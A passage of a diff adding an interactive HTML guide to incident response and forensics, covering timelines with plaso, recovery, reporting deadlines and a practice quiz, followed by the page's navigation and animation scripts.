+    <div class="trap"><b>Watch out</b><p><code>malfind</code> shows <strong>candidates</strong>. Browsers, .NET programs and security tools create the same kind of memory for good reasons. Check before you accuse.</p></div>
+    <div class="scen"><b class="h">Try it now</b><p>Download a practice memory image from the Volatility Foundation's sample list or MemLabs, and find the odd process.</p></div>
+  </div>
+</section>
+
+<!-- THE TIMELINE -->
+<section class="spread" id="timeline" data-name="The Timeline">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Events from email, laptop, file server and firewall placed on one line of time in UTC">
+      <path d="M30 180H450" class="k nf"/>
+      <rect x="16" y="40" width="100" height="54" rx="6" class="k fm"/>
+      <text x="66" y="63.5" text-anchor="middle" class="lbl" style="fill:#152430">02:13</text>
+      <text x="66" y="79.5" text-anchor="middle" class="sm" style="fill:#152430">invoice opened</text>
+      <rect x="130" y="40" width="100" height="54" rx="6" class="k fr"/>
+      <text x="180" y="63.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">02:14</text>
+      <text x="180" y="79.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">PowerShell</text>
+      <rect x="244" y="40" width="100" height="54" rx="6" class="k fr"/>
+      <text x="294" y="63.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">02:16</text>
+      <text x="294" y="79.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">FILE01 logon</text>
+      <rect x="358" y="40" width="106" height="54" rx="6" class="k fv"/>
+      <text x="411" y="63.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">02:19</text>
+      <text x="411" y="79.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">180 MB out</text>
+      <path d="M66 94V180" class="k nf"/>
+      <path d="M180 94V180" class="k nf"/>
+      <path d="M294 94V180" class="k nf"/>
+      <path d="M411 94V180" class="k nf"/>
+      <circle cx="66" cy="180" r="7" class="k fm"/>
+      <circle cx="180" cy="180" r="7" class="k fr"/>
+      <circle cx="294" cy="180" r="7" class="k fr"/>
+      <circle cx="411" cy="180" r="7" class="k fv"/>
+      <text x="66" y="206" text-anchor="middle" class="sm">email log</text>
+      <text x="180" y="206" text-anchor="middle" class="sm">EDR</text>
+      <text x="294" y="206" text-anchor="middle" class="sm">event log</text>
+      <text x="411" y="206" text-anchor="middle" class="sm">firewall</text>
+      <rect x="16" y="226" width="448" height="74" rx="6" class="k s1"/>
+      <text x="28" y="247" class="lbl">In MITRE ATT&amp;CK words</text>
+      <text x="28" y="265" class="sm">T1566 phishing · T1059.001 PowerShell</text>
+      <text x="28" y="283" class="sm">T1021.002 SMB · T1041 exfiltration over C2</text>
+      <rect x="16" y="312" width="448" height="56" rx="6" class="k s2"/>
+      <text x="28" y="333" class="lbl">Three quiet minutes</text>
+      <text x="28" y="351" class="sm">what happened between 02:16 and 02:19? Look there next</text>
+    </svg>
+    <div class="caption">PLATE 8 — Four logs, one line, one clock. The gaps tell you where to dig.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 8 · Putting it together</div>
+    <h2>Build one timeline</h2>
+    <p>One log shows one moment. Put them <b>together in time order</b> and the story appears.</p>
+    <ol><li>Convert everything to <b>UTC</b> and note each clock's error.</li><li>Write one row per event: time, source, machine, user, what happened, how sure you are.</li><li>Mark the first bad event (<b>patient zero</b>) and the last.</li><li>Look for gaps, then collect more evidence to fill them.</li><li>Take each new clue (hash, address, account) and search <b>every</b> machine for it.</li></ol>
+    <h3>Tools</h3>
+<pre><span class="p">$</span> log2timeline.py --storage-file case.plaso case-041.dd
+<span class="p">$</span> psort.py -o l2tcsv -w timeline.csv case.plaso</pre>
+    <p><b>Timesketch</b> lets a team tag and discuss the same timeline. A spreadsheet is fine for small cases.</p>
+    <h3>Which clues last?</h3>
+    <dl class="terms"><dt>Hash</dt><dd>easy for an attacker to change</dd><dt>IP, domain</dt><dd>a little harder</dd><dt>Tools</dt><dd>annoying to replace</dd><dt>Behaviour</dt><dd>hardest of all, so write detections for <b>behaviour</b></dd></dl>
+    <p>This idea is called the <b>Pyramid of Pain</b>.</p>
+    <dl class="terms"><dt>Dwell time</dt><dd>from first entry to detection</dd><dt>Root cause</dt><dd>the weakness, not the malware: "macros from the internet were allowed"</dd></dl>
+    <div class="trap"><b>Watch out</b><p>Attackers can change file dates (<strong>timestomping</strong>). On NTFS compare <code>$STANDARD_INFORMATION</code> with <code>$FILE_NAME</code>; if they disagree, look closer.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"First access 02:13 by phishing, data left at 02:19, and we isolated the laptop at 02:21."</p></div>
+  </div>
+</section>
+
+<!-- RECOVER & REPORT -->
+<section class="spread" id="report" data-name="Recover &amp; Report">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Clean rebuild, restore, monitor and report, with bars for detection and recovery time">
+      <rect x="16" y="24" width="100" height="56" rx="6" class="k fc"/>
+      <text x="66" y="48.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Rebuild</text>
+      <text x="66" y="64.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">clean image</text>
+      <rect x="132" y="24" width="100" height="56" rx="6" class="k fg"/>
+      <text x="182" y="48.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Restore</text>
+      <text x="182" y="64.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">tested backup</text>
+      <rect x="248" y="24" width="100" height="56" rx="6" class="k fm"/>
+      <text x="298" y="48.5" text-anchor="middle" class="lbl" style="fill:#152430">Patch</text>
+      <text x="298" y="64.5" text-anchor="middle" class="sm" style="fill:#152430">the way in</text>
+      <rect x="364" y="24" width="100" height="56" rx="6" class="k fv"/>
+      <text x="414" y="48.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Watch</text>
+      <text x="414" y="64.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">30+ days</text>
+      <path d="M116.0 52.0L129.0 52.0M122.0 48.2L129.0 52.0M122.0 55.8L129.0 52.0" class="k nf flow"/>
+      <path d="M232.0 52.0L245.0 52.0M238.0 48.2L245.0 52.0M238.0 55.8L245.0 52.0" class="k nf flow"/>
+      <path d="M348.0 52.0L361.0 52.0M354.0 48.2L361.0 52.0M354.0 55.8L361.0 52.0" class="k nf flow"/>
+      <rect x="16" y="104" width="448" height="116" rx="6" class="k fpa"/>
+      <text x="28" y="125" class="lbl">Page one of the report</text>
+      <text x="28" y="143" xml:space="preserve" class="sm">What   one laptop and one file share, phishing</text>
+      <text x="28" y="161" class="sm">Impact 180 MB of finance files were taken</text>
+      <text x="28" y="179" xml:space="preserve" class="sm">Now    contained 02:21, clean 14:00</text>
+      <text x="28" y="197" xml:space="preserve" class="sm">Next   block macros, add phishing-resistant MFA</text>
+      <text x="240" y="248" text-anchor="middle" class="lbl">Measure it</text>
+      <text x="150" y="274" text-anchor="end" class="sm">time to detect</text>
+      <text x="150" y="300" text-anchor="end" class="sm">time to contain</text>
+      <text x="150" y="326" text-anchor="end" class="sm">time to recover</text>
+      <rect x="164" y="262" width="14" height="16" rx="3" class="k fg"/>
+      <rect x="164" y="288" width="60" height="16" rx="3" class="k fm"/>
+      <rect x="164" y="314" width="280" height="16" rx="3" class="k fr"/>
+      <text x="240" y="360" text-anchor="middle" class="sm">1 minute · 7 minutes · 11 hours 46 minutes</text>
+    </svg>
+    <div class="caption">PLATE 9 — The machine is fixed on Tuesday. The company is fixed when page one is acted on.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 9 · Closing the case</div>
+    <h2>Recover, report, improve</h2>
+    <h3>Recover in a safe order</h3>
+    <ol><li><b>Rebuild</b> from a clean image. Don't "clean" a badly infected machine and hope.</li><li>Restore data from a backup made <b>before</b> first access, and scan it.</li><li>Fix the way in. Reset every credential that was exposed.</li><li>Reconnect in stages and watch the old clues for at least 30 days.</li></ol>
+    <h3>Write for three readers</h3>
+    <dl class="terms"><dt>Page 1</dt><dd>leaders: what happened, impact, risk now, decisions needed. No jargon</dd><dt>Middle</dt><dd>technical teams: timeline, scope, evidence, root cause</dd><dt>Appendix</dt><dd>hashes, addresses, custody forms, tool versions</dd></dl>
+    <p>Separate <b>what you know</b>, <b>what you believe</b> and <b>what you don't know</b>.</p>
+    <h3>Clocks that may be ticking</h3>
+    <div class="tbl"><table><tr><th>Rule</th><th>Deadline</th></tr><tr><td>GDPR</td><td>regulator within 72 hours of becoming aware, if people's data is at risk</td></tr><tr><td>US SEC, public companies</td><td>Form 8-K within 4 business days of deciding it is material</td></tr><tr><td>Contracts, cyber insurance</td><td>often 24 to 72 hours; read yours now</td></tr></table></div>
+    <p>These are pointers, not legal advice. Your lawyers decide.</p>
+    <h3>The blameless review</h3>
+    <ul><li>What worked? What slowed us down?</li><li>What would have caught it a step earlier?</li><li>Three actions at most, each with an owner and a date.</li></ul>
+    <div class="trap"><b>Watch out</b><p>"Human error" isn't a root cause. Ask why one click was enough to reach the finance share.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"Here is what we know, what we don't know yet, and what I need you to decide today."</p></div>
+  </div>
+</section>
+
+<!-- PRACTICE -->
+<section class="spread wide" id="practice" data-name="Practice">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 10 · Practice</div>
+    <h2>Eight decisions from real incidents</h2>
+    <p>In each one, two answers sound sensible. Pick the one that protects both the company and the evidence.</p>
+    <ul class="quiz">
+<li><div class="q">A laptop is running unknown malware. What do you do first?</div><ol><li>Reinstall Windows</li><li>Email the user</li><li>Switch it off</li><li>Isolate it from the network and leave it on</li></ol><details><summary>Show answer</summary><p><b>D.</b> Isolation stops the damage, and staying on keeps memory and connections available as evidence.</p></details></li>
+<li><div class="q">Which should you collect first?</div><ol><li>Memory</li><li>Printed logs</li><li>Last night's backup</li><li>The hard disk</li></ol><details><summary>Show answer</summary><p><b>A.</b> Memory vanishes when the power goes. This is the order of volatility.</p></details></li>
+<li><div class="q">The hash of your disk image differs from the hash of the original. What does it mean?</div><ol><li>The copy is not identical, so its value as evidence is in doubt</li><li>Nothing; hashes vary</li><li>The disk is encrypted</li><li>The image is compressed</li></ol><details><summary>Show answer</summary><p><b>A.</b> Identical data always gives the same hash. Document the difference and image again. (Bad sectors can also cause this.)</p></details></li>
+<li><div class="q">You reset a phished user's password, but the attacker keeps reading their mail. Why?</div><ol><li>DNS is cached</li><li>MFA is slow</li><li>Existing sessions, tokens or forwarding rules still work</li><li>The password was too short</li></ol><details><summary>Show answer</summary><p><b>C.</b> Revoke sessions and check mail rules, MFA devices and app consents.</p></details></li>
+<li><div class="q">Word starts powershell.exe with an encoded command. What is this most like?</div><ol><li>A backup job</li><li>A Windows update</li><li>A malicious macro running code</li><li>A printer problem</li></ol><details><summary>Show answer</summary><p><b>C.</b> Office programs rarely have a good reason to start PowerShell. Decode the command and isolate the machine.</p></details></li>
+<li><div class="q">You find one back door and delete it at once. What is the risk?</div><ol><li>The disk fills up</li><li>The report gets longer</li><li>None</li><li>The attacker is warned and uses another way in</li></ol><details><summary>Show answer</summary><p><b>D.</b> Understand the full scope first, then remove everything in one coordinated step, unless active damage forces you to act.</p></details></li>
+<li><div class="q">Security event 4624 with logon type 10 means what?</div><ol><li>The log was cleared</li><li>A service started</li><li>A successful Remote Desktop sign-in</li><li>A failed local sign-in</li></ol><details><summary>Show answer</summary><p><b>C.</b> 4624 is a success and type 10 is remote interactive, which is RDP.</p></details></li>
+<li><div class="q">Which is the best root cause statement?</div><ol><li>The malware was advanced</li><li>The user clicked a bad link</li><li>Macros from the internet were allowed and one account could read every finance file</li><li>The antivirus failed</li></ol><details><summary>Show answer</summary><p><b>C.</b> It names conditions you can change. The others describe events or blame people.</p></details></li>
+    </ul>
+  </div>
+</section>
+
+<div class="pager">
+  <button id="prev" type="button">← Back</button>
+  <span class="folio" id="folio"></span>
+  <button id="next" type="button">Turn page →</button>
+</div>
+</div>
+
+<script>
+(function(){
+  document.documentElement.classList.add('js');
+  var pages=[].slice.call(document.querySelectorAll('.spread'));
+  var tabs=document.getElementById('tabs'), i=0;
+  pages.forEach(function(p,n){
+    var a=document.createElement('a'); a.href='#'+p.id; a.textContent=(n?n+'. ':'')+p.dataset.name;
+    a.onclick=function(e){e.preventDefault();go(n)}; tabs.appendChild(a);
+  });
+  function go(n){
+    i=Math.max(0,Math.min(pages.length-1,n));
+    pages.forEach(function(p,k){p.classList.toggle('on',k===i)});
+    [].forEach.call(tabs.children,function(a,k){a.setAttribute('aria-current',k===i?'true':'false')});
+    document.getElementById('prev').disabled=i===0;
+    document.getElementById('next').disabled=i===pages.length-1;
+    document.getElementById('folio').textContent='page '+i+' of '+(pages.length-1);
+    try{history.replaceState(null,'','#'+pages[i].id)}catch(e){}
+    window.scrollTo({top:0});
+  }
+  document.getElementById('prev').onclick=function(){go(i-1)};
+  document.getElementById('next').onclick=function(){go(i+1)};
+  document.addEventListener('keydown',function(e){if(e.key==='ArrowRight')go(i+1);if(e.key==='ArrowLeft')go(i-1)});
+  var h=location.hash.slice(1), s=pages.findIndex(function(p){return p.id===h});
+  go(s<0?0:s);
+})();
+</script>
+
+<!-- TOCJS:BEGIN -->
+<script>
+(function(){
+  var toc=document.getElementById('contents'); if(!toc) return;
+  var first=document.querySelector('.spread'), num=0;
+  [].forEach.call(document.querySelectorAll('nav.tabs a'),function(a){
+    var p=document.getElementById(a.getAttribute('href').slice(1));
+    if(!p||p===first||p.dataset.example) return;
+    if(p===toc){a.textContent='\u2630 Contents';return;}
+    a.textContent=(++num)+'. '+a.textContent.replace(/^\d+\.\s*/,'');
+  });
+  function tab(id){return document.querySelector('nav.tabs a[href="#'+id+'"]');}
+  toc.addEventListener('click',function(e){
+    var g=e.target.closest('[data-goto]');
+    if(g){e.preventDefault();var t=tab(g.dataset.goto);if(t)t.click();return;}
+    var s=e.target.closest('[data-stage]');
+    if(s){var el=toc.querySelector('.toc-part.lv-'+s.dataset.stage);if(el)el.scrollIntoView({behavior:'smooth',block:'start'});}
+  });
+  var KEY='pb-toc:'+document.title, boxes=[].slice.call(toc.querySelectorAll('ul.topics input')), saved={};
+  try{saved=JSON.parse(localStorage.getItem(KEY)||'{}')||{};}catch(e){}
+  function paint(){
+    var done=0;
+    boxes.forEach(function(b){if(b.checked)done++;});
+    toc.querySelector('.toc-progress .bar i').style.width=(boxes.length?100*done/boxes.length:0)+'%';
+    toc.querySelector('.toc-progress .n').textContent=done+' of '+boxes.length+' topics mastered';
+    [].forEach.call(toc.querySelectorAll('.toc-part'),function(p){
+      var bs=p.querySelectorAll('ul.topics input'),d=0;
+      [].forEach.call(bs,function(b){if(b.checked)d++;});
+      p.querySelector('.cnt').textContent=d+'/'+bs.length;
+    });
+  }
+  boxes.forEach(function(b){
+    b.checked=!!saved[b.dataset.k];
+    b.addEventListener('change',function(){
+      if(b.checked)saved[b.dataset.k]=1;else delete saved[b.dataset.k];
+      try{localStorage.setItem(KEY,JSON.stringify(saved));}catch(e){}
+      paint();
+    });
+  });
+  toc.querySelector('.toc-reset').onclick=function(){
+    if(!confirm('Clear all ticks in this book?'))return;
+    saved={};boxes.forEach(function(b){b.checked=false;});
+    try{localStorage.removeItem(KEY);}catch(e){}
+    paint();
+  };
+  paint();
+})();
+</script>
+<!-- TOCJS:END -->
+<!-- pb-anim:start -->
+<script>window.PB_SCENES={"cover":[{"op":"go","steps":[{"path":{"pts":[[146.0,56.0],[176.0,56.0]]},"c":"r","t":"02:14"},{"path":{"pts":[[304.0,56.0],[334.0,56.0]]},"c":"b","t":"case opened","end":true}]},{"op":"seq","c":"y","d":1.4,"ids":[13,14,15,16]},{"op":"seq","c":"b","d":1.2,"ids":[17,19,21,23]},{"op":"ping","c":"r","ids":[0]},{"op":"mv","path":{"pts":[[183.0,306.0],[183.0,330.0]]},"c":"y","d":1.6},{"op":"mv","path":{"pts":[[298.0,306.0],[298.0,330.0]]},"c":"g","d":1.6,"b":0.6},{"op":"hl","c":"g","d":3.0,"ids":[25]}],"cycle":[{"op":"go","steps":[{"path":{"pts":[[300.0,66.0],[342.0,84.0]]},"c":"b","d":0.8},{"path":{"pts":[[402.0,134.0],[402.0,196.0]]},"c":"y","d":0.8},{"path":{"pts":[[342.0,246.0],[300.0,264.0]]},"c":"r","d":0.8},{"path":{"pts":[[180.0,264.0],[138.0,246.0]]},"c":"p","d":0.8},{"path":{"pts":[[78.0,196.0],[78.0,134.0]]},"c":"g","d":0.8},{"path":{"pts":[[138.0,84.0],[180.0,66.0]]},"c":"b","t":"better","d":1.0,"end":true}]},{"op":"go","steps":[{"path":{"pts":[[402.0,196.0],[402.0,134.0]]},"c":"r","t":"new clue","d":2.0,"b":2.0}]},{"op":"seq","c":"y","d":1.0,"ids":[0,3,6,9,12,15]},{"op":"hl","c":"b","d":3.0,"ids":[26]}],"triage":[{"op":"go","steps":[{"path":{"pts":[[126.0,60.0],[186.0,60.0]]},"c":"r"},{"hl":[3],"c":"y"},{"path":{"pts":[[296.0,60.0],[354.0,60.0]]},"c":"y","t":"real"},{"hl":[6],"c":"y"},{"path":{"pts":[[409.0,90.0],[409.0,130.0]]},"c":"r","t":"SEV 1","end":false}]},{"op":"mv","path":{"pts":[[241.0,90.0],[241.0,130.0]]},"c":"g","d":3.0},{"op":"type","b":0.6,"d":5.0,"ids":[21,22]},{"op":"seq","c":"b","d":2.4,"ids":[25,26]},{"op":"ping","c":"r","ids":[14]}],"contain":[{"op":"go","steps":[{"path":{"pts":[[180.0,58.0],[136.0,58.0]]},"c":"r","t":"data","end":false}]},{"op":"go","steps":[{"path":{"pts":[[207.0,86.0],[142.0,140.0]]},"c":"r","end":false,"b":0.4}]},{"op":"go","steps":[{"path":{"pts":[[240.0,86.0],[240.0,140.0]]},"c":"r","end":false,"b":0.8}]},{"op":"go","steps":[{"path":{"pts":[[273.0,86.0],[338.0,140.0]]},"c":"r","end":false,"b":1.2}]},{"op":"mv","path":{"pts":[[344.0,58.0],[300.0,58.0]]},"c":"g","t":"collect","d":2.0},{"op":"seq","c":"g","d":1.6,"ids":[22,23,24]},{"op":"seq","c":"r","d":1.6,"ids":[27,28,29]},{"op":"hl","c":"y","d":3.0,"ids":[30]}],"volatile":[{"op":"go","steps":[{"hl":[0],"c":"r","d":1.3},{"hl":[2],"c":"y","d":1.3},{"hl":[4],"c":"g","d":1.3},{"hl":[6],"c":"b","d":1.3},{"hl":[8],"c":"p","d":1.3}]},{"op":"evap","d":3.0,"ids":[1]},{"op":"evap","d":5.0,"ids":[3]},{"op":"mv","path":{"pts":[[456.0,42.0],[456.0,264.0]]},"c":"k","d":6.5,"n":1},{"op":"hl","c":"y","d":3.0,"ids":[11]}],"image":[{"op":"go","steps":[{"path":{"pts":[[126.0,60.0],[182.0,60.0]]},"c":"b","t":"read","end":true},{"path":{"pts":[[298.0,60.0],[354.0,60.0]]},"c":"g","t":"copy","end":true}]},{"op":"go","steps":[{"path":{"pts":[[182.0,60.0],[126.0,60.0]]},"c":"r","t":"write","end":false,"b":1.0}]},{"op":"seq","c":"g","d":1.8,"ids":[11,14]},{"op":"ok","at":[240.0,118.0],"b":2.0},{"op":"lines","d":0.8,"ids":[20,21,22,23]},{"op":"gx","d":6.0,"ids":[6]}],"artifacts":[{"op":"type","b":0.4,"d":5.0,"ids":[22,23,24,25]},{"op":"seq","c":"y","d":2.0,"ids":[0,5,10,15]},{"op":"seq","c":"r","d":2.0,"b":1.0,"ids":[3,9,13,19]}],"memory":[{"op":"draw","d":0.6,"ids":[11,12,13]},{"op":"go","steps":[{"hl":[0],"c":"b"},{"hl":[2],"c":"b"},{"hl":[4],"c":"y"},{"hl":[6],"c":"r"},{"path":{"pts":[[288.0,208.0],[340.0,208.0]]},"c":"r","t":"beacon","end":false}]},{"op":"seq","c":"g","d":1.3,"ids":[17,18,19,20,21]},{"op":"seq","c":"r","d":1.8,"ids":[24,25,26,27]},{"op":"ping","c":"r","ids":[6]}],"timeline":[{"op":"go","steps":[{"hl":[17],"c":"y","d":1.1},{"path":{"pts":[[66.0,180.0],[180.0,180.0]]},"c":"r"},{"hl":[18],"c":"r","d":0.8},{"path":{"pts":[[180.0,180.0],[294.0,180.0]]},"c":"r"},{"hl":[19],"c":"r","d":0.8},{"path":{"pts":[[294.0,180.0],[411.0,180.0]]},"c":"p","t":"180 MB","end":false}]},{"op":"pop","d":0.6,"sets":[[1,2,3,13],[4,5,6,14],[7,8,9,15],[10,11,12,16]]},{"op":"seq","c":"b","d":2.4,"ids":[27,28]},{"op":"hl","c":"y","d":3.0,"ids":[29]}],"report":[{"op":"go","steps":[{"path":{"pts":[[116.0,52.0],[132.0,52.0]]},"c":"b","end":true},{"path":{"pts":[[232.0,52.0],[248.0,52.0]]},"c":"g","end":true},{"path":{"pts":[[348.0,52.0],[364.0,52.0]]},"c":"y","end":true}]},{"op":"lines","d":0.8,"ids":[17,18,19,20]},{"op":"gx","d":6.0,"ids":[25,26,27]},{"op":"swap","d":1.8,"list":["day 1: quiet","day 12: quiet","day 30: close"],"ids":[11]}]};</script>
+<style>
+.pb-replay{align-self:flex-start;font:600 12px var(--mono,monospace);color:var(--muted);background:transparent;border:1.5px solid var(--rule);border-radius:99px;padding:4px 12px;cursor:pointer}
+.pb-replay:hover{color:var(--ink);border-color:var(--ink)}
+.pb-replay:focus-visible,#pb-motion:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.pb-still .flow,.pb-still .spread.on .leaf{animation:none!important}
+.pb-x{pointer-events:none}
+.plate svg .pb-x text{font:600 10.5px var(--mono,monospace);text-anchor:middle;stroke:none}
+</style>
+<script>
+(function(){
+  if(!window.Element||!Element.prototype.animate)return;
+  var SCENES=window.PB_SCENES||{}, KEY='pb-motion', NS='http://www.w3.org/2000/svg';
+  var reduce=window.matchMedia&&matchMedia('(prefers-reduced-motion: reduce)').matches, on=!reduce;
+  try{var v=localStorage.getItem(KEY);if(v==='off')on=false;if(v==='on')on=true;}catch(e){}
+  var COL={b:'var(--cobalt,#2F5BEA)',r:'var(--coral,#E25A3A)',g:'var(--mint,#2FA383)',y:'var(--marigold,#F0A630)',p:'var(--plum,#7A4FC9)',k:'var(--ink,#152430)'};
+  var POP='cubic-bezier(.3,1.6,.5,1)', EASE='cubic-bezier(.2,.8,.2,1)';
+  var live=[],timers=[],undo=[];
+
+  function stopAll(){
+    live.forEach(function(a){try{a.cancel()}catch(e){}});live=[];
+    timers.forEach(clearInterval);timers=[];
+    undo.forEach(function(f){f()});undo=[];
+    [].forEach.call(document.querySelectorAll('.pb-x'),function(d){d.remove()});
+  }
+  function run(el,frames,opts){var a=el.animate(frames,opts);live.push(a);return a;}
+  function every(ms,f){timers.push(setInterval(f,ms));}
+  function mk(tag,at,parent){var e=document.createElementNS(NS,tag);for(var k in at)e.setAttribute(k,at[k]);if(parent)parent.appendChild(e);return e;}
+  function layer(svg){return mk('g',{'class':'pb-x'},svg);}
+
+  function parts(svg){
+    return [].filter.call(svg.querySelectorAll('rect,circle,ellipse,polygon,path,line,polyline,text,use,image'),function(el){
+      return !el.closest('defs,marker,clipPath,mask,pattern,symbol,.pb-x');
+    });
+  }
+  function toRoot(svg,el){
+    try{return svg.getScreenCTM().inverse().multiply(el.getScreenCTM())}catch(e){return svg.createSVGMatrix()}
+  }
+  function box(svg,el){
+    var b=el.getBBox(),m=toRoot(svg,el);
+    return {x:m.a*b.x+m.e,y:m.d*b.y+m.f,w:m.a*b.width,h:m.d*b.height};
+  }
+  function geom(el){
+    var t=el.tagName,g=function(a){return el.getAttribute(a)||0};
+    if(t==='path')return g('d');
+    if(t==='line')return 'M'+g('x1')+' '+g('y1')+'L'+g('x2')+' '+g('y2');
+    var p=(el.getAttribute('points')||'').trim();return p?'M'+p:'M0 0';
+  }
+  /* a route is "x y x y ..." (own coordinates), {el:n,rev:bool} or {d:path} */
+  function route(svg,E,p){
+    var d,m=null,rev=false,sub=null;
+    if(p.pts)d='M'+p.pts.map(function(q){return q[0]+' '+q[1]}).join('L');
+    else if(p.d)d=p.d;
+    else{d=geom(E[p.el]);m=toRoot(svg,E[p.el]);rev=p.rev;
+      sub=d.match(/[Mm][^Mm]*/g);if(sub&&sub.length>1&&d.indexOf('m')<0)d=sub[p.sub||0]||sub[0];}
+    var path=mk('path',{d:d}),len=0,out=[],n,i,q;
+    try{len=path.getTotalLength()}catch(e){}
+    n=Math.max(2,Math.min(40,Math.ceil(len/9)));
+    for(i=0;i<=n;i++){q=path.getPointAtLength(len*i/n);out.push(m?{x:m.a*q.x+m.c*q.y+m.e,y:m.b*q.x+m.d*q.y+m.f}:{x:q.x,y:q.y});}
+    if(rev)out.reverse();
+    out.len=len;return out;
+  }
+  function packet(L,c,label){
+    var g=mk('g',{},L);
+    if(label){
+      var w=label.length*6.4+14;
+      var r=mk('rect',{x:-w/2,y:-10,width:w,height:20,rx:10},g);r.style.fill=COL[c];r.style.stroke='var(--ink)';r.style.strokeWidth='1.5';
+      var t=mk('text',{y:3.8},g);t.textContent=label;t.style.fill=c==='y'?'#152430':'var(--leaf,#fff)';
+    }else{
+      var o=mk('circle',{r:6},g);o.style.fill=COL[c];o.style.stroke='var(--ink)';o.style.strokeWidth='1.5';
+    }
+    return g;
+  }
+  function badge(L,x,y,good){
+    var p=mk('g',{transform:'translate('+x+' '+y+')'},L),g=mk('g',{},p);
+    var c=mk('circle',{r:10},g);c.style.fill=good?COL.g:COL.r;c.style.stroke='var(--ink)';c.style.strokeWidth='1.5';
+    var k=mk('path',{d:good?'M-4.5 .5L-1 4L5 -4':'M-4 -4L4 4M4 -4L-4 4'},g);
+    k.style.fill='none';k.style.stroke='#fff';k.style.strokeWidth='2.6';k.style.strokeLinecap='round';
+    return g;
+  }
+  function outline(svg,L,el,c){
+    var b=box(svg,el),o;
+    if(el.tagName==='circle')o=mk('circle',{cx:b.x+b.w/2,cy:b.y+b.h/2,r:b.w/2+2.5},L);
+    else{var pad=el.tagName==='text'?4:1.5;o=mk('rect',{x:b.x-pad,y:b.y-pad,width:b.w+2*pad,height:b.h+2*pad,rx:6},L);}
+    o.style.fill='none';o.style.stroke=COL[c];o.style.strokeWidth='4';return o;
+  }
+  /* visible only between a and b (fractions of the period) */
+  function win(a,b,extra){
+    var s=.004,f=[{opacity:0,offset:0}];
+    a=Math.max(s,a);b=Math.min(1-2*s,b);
+    f.push({opacity:0,offset:a-s/2});
+    f.push(Object.assign({opacity:1,offset:a},extra&&extra[0]));
+    f.push(Object.assign({opacity:1,offset:b},extra&&extra[1]));
+    f.push({opacity:0,offset:b+s},{opacity:0,offset:1});return f;
+  }
+
+  var OPS={
+    mv:function(o,svg,E,L){
+      var pts=route(svg,E,o.path),d=(o.d||Math.max(1.4,pts.len/85))*1000,n=o.n||1;
+      for(var i=0;i<n;i++){
+        var g=packet(L,o.c||'r',o.t),k=pts.map(function(p,j){var z=j===0||j===pts.length-1;return {transform:'translate('+p.x+'px,'+p.y+'px)',opacity:z?0:1};});
+        g.style.opacity=0;
+        run(g,k,{duration:d,delay:(o.b||0)*1000+i*d/n,iterations:Infinity});
+      }
+    },
+    go:function(o,svg,E,L){
+      var at=0,P=[];
+      o.steps.forEach(function(s){
+        var pts=s.path?route(svg,E,s.path):null,dur=s.d||(pts?Math.max(.9,Math.min(2.2,pts.len/130)):1.1);
+        P.push({s:s,pts:pts,a:at,b:at+dur});at+=dur+(s.end!==undefined?.75:.12);
+      });
+      var T=at+(o.rest===undefined?.7:o.rest),opt={duration:T*1000,delay:(o.b||0)*1000,iterations:Infinity};
+      P.forEach(function(q){
+        var s=q.s,a=q.a/T,b=q.b/T;
+        (s.hl||[]).forEach(function(i){var u=outline(svg,L,E[i],s.c||'y');u.style.opacity=0;run(u,win(a,(q.b+(s.end!==undefined?.6:.1))/T),opt);});
+        if(!q.pts)return;
+        var g=packet(L,s.c||'r',s.t),n=q.pts.length-1,f=[],e=.003;
+        a=Math.max(.004,a);
+        f.push({opacity:0,offset:0},{opacity:0,offset:a-e});
+        q.pts.forEach(function(p,j){f.push({opacity:1,offset:a+(b-a)*j/n,transform:'translate('+p.x+'px,'+p.y+'px)'});});
+        f.push({opacity:0,offset:Math.min(.998,b+e)},{opacity:0,offset:1});
+        g.style.opacity=0;run(g,f,opt);
+        if(s.end!==undefined){
+          var z=q.pts[n],k=badge(L,z.x,z.y,s.end);k.style.opacity=0;
+          var t0=b,t1=Math.min(.996,(q.b+.68)/T),mid=Math.min(t1-.001,t0+.16/T);
+          run(k,[{opacity:0,offset:0},{opacity:0,transform:'scale(.3)',offset:t0},{opacity:1,transform:'scale(1.25)',offset:mid},{opacity:1,transform:'scale(1)',offset:t1},{opacity:0,transform:'scale(1)',offset:Math.min(.999,t1+.002)},{opacity:0,offset:1}],opt);
+        }
+      });
+    },
+    seq:function(o,svg,E,L){
+      var n=o.ids.length,st=o.d||1.1,T=n*st+.01;
+      o.ids.forEach(function(i,k){var u=outline(svg,L,E[i],o.c||'y');u.style.opacity=0;run(u,win(k/n,(k+.94)/n),{duration:T*1000,delay:(o.b||0)*1000,iterations:Infinity});});
+    },
+    hl:function(o,svg,E,L){o.ids.forEach(function(i){var u=outline(svg,L,E[i],o.c||'y');run(u,[{opacity:0},{opacity:1},{opacity:0}],{duration:(o.d||1.8)*1000,delay:(o.b||0)*1000,iterations:Infinity,easing:'ease-in-out',fill:'backwards'});});},
+    ping:function(o,svg,E,L){
+      o.ids.forEach(function(i,k){var b=box(svg,E[i]);ring(L,b.x+b.w/2,b.y+b.h/2,Math.max(9,Math.min(26,Math.min(b.w,b.h)/2)),o.c||'r',(o.b||0)+k*.3,o.d||1.8);});
+    },
+    rad:function(o,svg,E,L){for(var i=0;i<3;i++)ring(L,o.at[0],o.at[1],o.r||12,o.c||'b',(o.b||0)+i*(o.d||2.4)/3,o.d||2.4);},
